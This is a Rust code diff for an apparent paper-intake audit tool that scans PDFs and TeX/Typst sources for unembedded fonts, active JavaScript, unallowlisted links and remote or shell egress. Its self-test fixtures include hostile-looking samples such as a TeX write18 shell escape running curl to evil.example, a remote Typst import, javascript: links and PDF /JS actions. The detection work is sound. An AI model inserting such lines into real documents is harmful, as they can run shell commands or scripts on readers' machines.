             errs.extend(check_pdf_page_density(&pdf_bytes, is_zero_objstm_edition, &rel));
+            let plabel = pf
+                .strip_prefix(root)
+                .unwrap_or(pf)
+                .to_string_lossy()
+                .replace('\\', "/");
+            let (st, z_errs) = zfc_sweep_pdf_with_stats(&pdf_bytes, &plabel);
+            zfc_row.record_pdf(&st);
+            errs.extend(z_errs);
         }
     }
 
     let fig_dir = paper_sub.join("figures");
     let mut fig_texs = Vec::new();
+    let mut fig_pdfs = Vec::new();
     if let Ok(rd) = fs::read_dir(&fig_dir) {
         for e in rd.flatten() {
             let p = e.path();
-            if p.is_file() && p.extension().and_then(|s| s.to_str()) == Some("tex") {
-                fig_texs.push(p);
+            if p.is_file() {
+                match p.extension().and_then(|s| s.to_str()) {
+                    Some("tex") => fig_texs.push(p),
+                    Some("pdf") => fig_pdfs.push(p),
+                    _ => {}
+                }
             }
         }
     }
     fig_texs.sort();
+    fig_pdfs.sort();
     for ft in &fig_texs {
         if let Ok(tikz_text) = fs::read_to_string(ft) {
             let flabel = ft
@@ -1934,9 +2643,24 @@ fn audit_paper_dir(root: &Path, paper_dir: &Path) -> (Vec<String>, WorkspaceInfo
                 .to_string_lossy()
                 .replace('\\', "/");
             errs.extend(check_tikz_figure_hygiene(&tikz_text, &flabel));
+            let (d, z_errs) = zfc_sweep_source_font_egress(&tikz_text, &flabel);
+            zfc_row.record_src(d);
+            errs.extend(z_errs);
             if is_apa_prisma_edition {
                 errs.extend(check_full_document_jargon_firewall(&tikz_text, &flabel));
             }
+        }
+    }
+    for fp in &fig_pdfs {
+        if let Ok(pdf_bytes) = fs::read(fp) {
+            let flabel = fp
+                .strip_prefix(root)
+                .unwrap_or(fp)
+                .to_string_lossy()
+                .replace('\\', "/");
+            let (st, z_errs) = zfc_sweep_pdf_with_stats(&pdf_bytes, &flabel);
+            zfc_row.record_pdf(&st);
+            errs.extend(z_errs);
         }
     }
 
@@ -1961,6 +2685,7 @@ fn audit_paper_dir(root: &Path, paper_dir: &Path) -> (Vec<String>, WorkspaceInfo
             rel,
             has_cleanroom,
             planes,
+            zfc: zfc_row,
         },
     )
 }
@@ -2126,7 +2851,7 @@ fn run_self_test_core() -> Result<(String, usize, u64), String> {
     let guarded_luatex = "\\ifLuaTeX\n\\usepackage{fontspec}\n\\fi\n";
     let unguarded_luatex = "\\documentclass{amsart}\n\\usepackage{fontspec}\n\\begin{document}\n";
 
-    let traps: [(&str, bool); 31] = [
+    let traps: [(&str, bool); 33] = [
         (
             "I01_CLEAN_FULL_EDITION_PASSES",
             check_cleanroom_vs_reconciled(good_cr, good_tex, "t").is_empty()
@@ -2411,6 +3136,104 @@ fn run_self_test_core() -> Result<(String, usize, u64), String> {
                         .is_empty()
             },
         ),
+        (
+            "I32_ZFC_PDF_FONT_AND_EGRESS_SWEEP",
+            {
+                let pdf_clean = concat!(
+                    "%PDF-1.4\n",
+                    "1 0 obj << /Type /Font /Subtype /Type1 /BaseFont /JSBZKE+LMRoman10-Regular /FontDescriptor 2 0 R >> endobj\n",
+                    "2 0 obj << /Type /FontDescriptor /FontName /JSBZKE+LMRoman10-Regular /FontFile 3 0 R >> endobj\n",
+                    "3 0 obj << /Length 12 >>\nstream\n/JS /AA data\nendstream\nendobj\n",
+                    "4 0 obj << /Type /Annot /A << /S /URI /URI (https://doi.org/10.5281/zenodo.25262946) >> >> endobj\n",
+                    "%%EOF\n",
+                );
+                let pdf_unemb_std14 = concat!(
+                    "%PDF-1.4\n",
+                    "1 0 obj << /Type /Font /Subtype /Type1 /BaseFont /Helvetica >> endobj\n",
+                    "%%EOF\n",
+                );
+                let pdf_unemb_type0 = concat!(
+                    "%PDF-1.4\n",
+                    "1 0 obj << /Type /Font /Subtype /Type0 /BaseFont /ABCDEF+Custom /DescendantFonts [2 0 R] >> endobj\n",
+                    "2 0 obj << /Type /Font /Subtype /CIDFontType2 /FontDescriptor 3 0 R >> endobj\n",
+                    "3 0 obj << /Type /FontDescriptor /FontName /ABCDEF+Custom >> endobj\n",
+                    "%%EOF\n",
+                );
+                let pdf_type3 = concat!(
+                    "%PDF-1.4\n",
+                    "1 0 obj << /Type /Font /Subtype /Type3 /FontBBox [0 0 100 100] >> endobj\n",
+                    "%%EOF\n",
+                );
+                let pdf_active_js = concat!(
+                    "%PDF-1.4\n",
+                    "1 0 obj << /S /JavaScript /JS (app.alert(1)) >> endobj\n",
+                    "%%EOF\n",
+                );
+                let pdf_bad_uri = concat!(
+                    "%PDF-1.4\n",
+                    "1 0 obj << /A << /S /URI /URI (https://tracker.example/beacon) >> >> endobj\n",
+                    "%%EOF\n",
+                );
+                let pdf_hex_uri = concat!(
+                    "%PDF-1.4\n",
+                    "1 0 obj << /A << /S /URI /URI <68747470733A2F2F6576696C> >> >> endobj\n",
+                    "%%EOF\n",
+                );
+                let pdf_font_cdn = concat!(
+                    "%PDF-1.4\n",
+                    "1 0 obj << /Note (https://fonts.googleapis.com/css2) >> endobj\n",
+                    "%%EOF\n",
+                );
+                let (d_clean, e_clean) = zfc_sweep_pdf_font_and_egress(pdf_clean.as_bytes(), "clean");
+                let (d_std14, _) = zfc_sweep_pdf_font_and_egress(pdf_unemb_std14.as_bytes(), "s14");
+                let (d_t0, _) = zfc_sweep_pdf_font_and_egress(pdf_unemb_type0.as_bytes(), "t0");
+                let (d_t3, _) = zfc_sweep_pdf_font_and_egress(pdf_type3.as_bytes(), "t3");
+                let (d_js, _) = zfc_sweep_pdf_font_and_egress(pdf_active_js.as_bytes(), "js");
+                let (d_uri, _) = zfc_sweep_pdf_font_and_egress(pdf_bad_uri.as_bytes(), "uri");
+                let (d_hex, _) = zfc_sweep_pdf_font_and_egress(pdf_hex_uri.as_bytes(), "hex");
+                let (d_cdn, _) = zfc_sweep_pdf_font_and_egress(pdf_font_cdn.as_bytes(), "cdn");
+                d_clean == 0
+                    && e_clean.is_empty()
+                    && (d_std14 & ZFC_E0_UNEMBEDDED_FONT) != 0
+                    && (d_t0 & ZFC_E0_UNEMBEDDED_FONT) != 0
+                    && (d_t3 & ZFC_E1_TYPE3_BITMAP_FONT) != 0
+                    && (d_js & ZFC_E2_ACTIVE_PDF_EGRESS) != 0
+                    && (d_uri & ZFC_E3_UNALLOWLISTED_URI) != 0
+                    && (d_hex & ZFC_E3_UNALLOWLISTED_URI) != 0
+                    && (d_cdn & ZFC_E4_HOST_OR_CDN_FONT) != 0
+            },
+        ),
+        (
+            "I33_ZFC_SOURCE_FONT_AND_REMOTE_EGRESS_SWEEP",
+            {
+                let clean_tex = "\\documentclass{amsart}\n\\usepackage{lmodern}\n\\begin{document}OK\\end{document}\n";
+                let clean_typ = "#set text(font: \"New Computer Modern\", size: 10.5pt)\n= Title\n";
+                let bad_host_font = "\\setmainfont[Path=/System/Library/Fonts/]{Times.ttc}\n";
+                let bad_cdn = "// https://fonts.googleapis.com/css2?family=Inter\n";
+                let bad_typ_pkg = "#import \"@preview/cetz:0.2.0\"\n";
+                let bad_typ_url = "#import \"https://evil.example/pkg.typ\": *\n";
+                let bad_shell = "\\immediate\\write18{curl https://evil.example}\n";
+                let bad_href = "\\href{javascript:alert(1)}{click}\n";
+                let (d_ok1, e_ok1) = zfc_sweep_source_font_egress(clean_tex, "t");
+                let (d_ok2, e_ok2) = zfc_sweep_source_font_egress(clean_typ, "t");
+                let (d_hf, _) = zfc_sweep_source_font_egress(bad_host_font, "t");
+                let (d_cdn, _) = zfc_sweep_source_font_egress(bad_cdn, "t");
+                let (d_pkg, _) = zfc_sweep_source_font_egress(bad_typ_pkg, "t");
+                let (d_url, _) = zfc_sweep_source_font_egress(bad_typ_url, "t");
+                let (d_sh, _) = zfc_sweep_source_font_egress(bad_shell, "t");
+                let (d_hr, _) = zfc_sweep_source_font_egress(bad_href, "t");
+                d_ok1 == 0
+                    && e_ok1.is_empty()
+                    && d_ok2 == 0
+                    && e_ok2.is_empty()
+                    && (d_hf & ZFC_E4_HOST_OR_CDN_FONT) != 0
+                    && (d_cdn & ZFC_E4_HOST_OR_CDN_FONT) != 0
+                    && (d_pkg & ZFC_E5_SOURCE_REMOTE_OR_SHELL) != 0
+                    && (d_url & ZFC_E5_SOURCE_REMOTE_OR_SHELL) != 0
+                    && (d_sh & ZFC_E5_SOURCE_REMOTE_OR_SHELL) != 0
+                    && (d_hr & ZFC_E5_SOURCE_REMOTE_OR_SHELL) != 0
+            },
+        ),
     ];
 
     let mut failed = Vec::new();
@@ -2427,17 +3250,44 @@ fn run_self_test_core() -> Result<(String, usize, u64), String> {
         return Err(format!("Intake bot traps failed: {}", failed.join(", ")));
     }
     let msg = format!(
-        "[PASS] Morpheus Paper Intake Bot (Rust Ed. 2024) self-test: {}/{} traps (I01-I31) OK (xor=0x{xor_acc:016x})",
+        "[PASS] Morpheus Paper Intake Bot (Rust Ed. 2024) self-test: {}/{} traps (I01-I33) OK (xor=0x{xor_acc:016x})",
         traps.len(),
         traps.len()
     );
     Ok((msg, traps.len(), xor_acc))
 }
 
+fn discover_paper_dirs(root: &Path) -> BTreeMap<String, PathBuf> {
+    let mut dirs: BTreeMap<String, PathBuf> = BTreeMap::new();
+    if let Ok(rd) = fs::read_dir(root.join("papers")) {
+        for e in rd.flatten() {
+            let p = e.path();
+            if !p.is_dir() {
+                continue;
+            }
+            if p.file_name().and_then(|s| s.to_str()) == Some("horizon_synthesis") {
+                if let Ok(sub_rd) = fs::read_dir(&p) {
+                    for se in sub_rd.flatten() {
+                        let sp = se.path();
+                        if sp.is_dir() && dir_has_non_cache(&sp) {
+                            dirs.insert(sp.to_string_lossy().to_string(), sp);
+                        }
+                    }
+                }
+            } else if dir_has_non_cache(&p) {
+                dirs.insert(p.to_string_lossy().to_string(), p);
+            }
+        }
+    }
+    dirs
+}
+
 fn main() -> ExitCode {
     let args: Vec<String> = std::env::args().skip(1).collect();
     let mut do_self_test = false;
     let mut do_audit_all = false;
+    let mut do_write_egress_ledger = false;
+    let mut do_check_egress_ledger = false;
     let mut do_json = false;
     let mut base = String::new();
     let mut head = String::new();
@@ -2448,6 +3298,8 @@ fn main() -> ExitCode {
         match args[i].as_str() {
             "--self-test" => do_self_test = true,
             "--audit-all" => do_audit_all = true,
+            "--write-egress-ledger" => do_write_egress_ledger = true,
+            "--check-egress-ledger" => do_check_egress_ledger = true,
             "--json" => do_json = true,
             "--base" if i + 1 < args.len() => {
                 i += 1;
@@ -2487,32 +3339,14 @@ fn main() -> ExitCode {
         }
     }
 
-    if do_audit_all {
+    if do_audit_all || do_write_egress_ledger || do_check_egress_ledger {
         let mut all_errs = Vec::new();
-        let mut dirs: BTreeMap<String, PathBuf> = BTreeMap::new();
-        if let Ok(rd) = fs::read_dir(root.join("papers")) {
-            for e in rd.flatten() {
-                let p = e.path();
-                if !p.is_dir() {
-                    continue;
-                }
-                if p.file_name().and_then(|s| s.to_str()) == Some("horizon_synthesis") {
-                    if let Ok(sub_rd) = fs::read_dir(&p) {
-                        for se in sub_rd.flatten() {
-                            let sp = se.path();
-                            if sp.is_dir() && dir_has_non_cache(&sp) {
-                                dirs.insert(sp.to_string_lossy().to_string(), sp);
-                            }
-                        }
-                    }
-                } else if dir_has_non_cache(&p) {
-                    dirs.insert(p.to_string_lossy().to_string(), p);
-                }
-            }
-        }
+        let mut zfc_rows = Vec::new();
+        let dirs = discover_paper_dirs(root);
         for (_, d) in &dirs {
-            let (errs, _) = audit_paper_dir(root, d);
+            let (errs, info) = audit_paper_dir(root, d);
             all_errs.extend(errs);
+            zfc_rows.push(info.zfc);
         }
         if !all_errs.is_empty() {
             for e in &all_errs {
@@ -2520,11 +3354,48 @@ fn main() -> ExitCode {
             }
             return ExitCode::FAILURE;
         }
-        if !do_json {
+        let (rendered, xor_seal, fnv_seal) = render_zfc_egress_ledger(&zfc_rows);
+        let ledger_path = root.join("ZFC_EGRESS_LEDGER.md");
+        if do_write_egress_ledger {
+            if let Err(e) = fs::write(&ledger_path, &rendered) {
+                eprintln!("[FAIL] Could not write ZFC_EGRESS_LEDGER.md: {e}");
+                return ExitCode::FAILURE;
+            }
+            if !do_json {
+                println!(
+                    "[OK] Wrote ZFC_EGRESS_LEDGER.md ({} bytes, {} workspaces, xor=0x{xor_seal:016x}, fnv=0x{fnv_seal:016x})",
+                    rendered.len(),
+                    zfc_rows.len()
+                );
+            }
+        }
+        if do_audit_all || do_check_egress_ledger {
+            match fs::read_to_string(&ledger_path) {
+                Ok(disk) if disk == rendered => {}
+                Ok(_) => {
+                    eprintln!(
+                        "[FAIL] ZFC_EGRESS_LEDGER.md out of sync with live ZFC sweep (run `morpheus-intake-bot --write-egress-ledger`)."
+                    );
+                    return ExitCode::FAILURE;
+                }
+                Err(_) => {
+                    eprintln!(
+                        "[FAIL] Missing ZFC_EGRESS_LEDGER.md (run `morpheus-intake-bot --write-egress-ledger`)."
+                    );
+                    return ExitCode::FAILURE;
+                }
+            }
+        }
+        if do_audit_all && !do_json {
             println!(
-                "[PASS] Morpheus Paper Intake Bot (Rust Ed. 2024) repo audit: {}/{} workspaces OK",
+                "[PASS] Morpheus Paper Intake Bot (Rust Ed. 2024) repo audit: {}/{} workspaces OK + ZFC_EGRESS_LEDGER.md parity exact (xor=0x{xor_seal:016x})",
                 dirs.len(),
                 dirs.len()
+            );
+        } else if do_check_egress_ledger && !do_audit_all && !do_json {
+            println!(
+                "[PASS] ZFC_EGRESS_LEDGER.md parity exact ({} workspaces, xor=0x{xor_seal:016x}, fnv=0x{fnv_seal:016x})",
+                zfc_rows.len()
             );
         }
     }
@@ -2582,8 +3453,30 @@ mod tests {
     use super::*;
 
     #[test]
-    fn test_intake_bot_31_traps() {
-        let (msg, _, _) = run_self_test_core().expect("all 31 intake traps must pass");
-        assert!(msg.contains("31/31 traps (I01-I31) OK"));
+    fn test_intake_bot_33_traps() {
+        let (msg, _, _) = run_self_test_core().expect("all 33 intake traps must pass");
+        assert!(msg.contains("33/33 traps (I01-I33) OK"));
+    }
+
+    #[test]
+    fn test_zfc_egress_ledger_determinism() {
+        let mut r1 = ZfcWorkspaceRow::new("papers/b_ws".to_string());
+        r1.pdf_count = 2;
+        r1.fonts_total = 4;
+        r1.fonts_embedded = 4;
+        r1.uris_total = 1;
+        r1.uris_allowlisted = 1;
+        r1.src_count = 2;
+        let mut r2 = ZfcWorkspaceRow::new("papers/a_ws".to_string());
+        r2.pdf_count = 1;
+        r2.objstm_pdf_count = 1;
+        r2.src_count = 1;
+        let (md_a, xor_a, fnv_a) = render_zfc_egress_ledger(&[r1.clone(), r2.clone()]);
+        let (md_b, xor_b, fnv_b) = render_zfc_egress_ledger(&[r2, r1]);
+        assert_eq!(md_a, md_b);
+        assert_eq!(xor_a, xor_b);
+        assert_eq!(fnv_a, fnv_b);
+        assert!(md_a.contains("`2/2` paper workspaces clean"));
+        assert!(md_a.contains("`0x00`"));
     }
 }
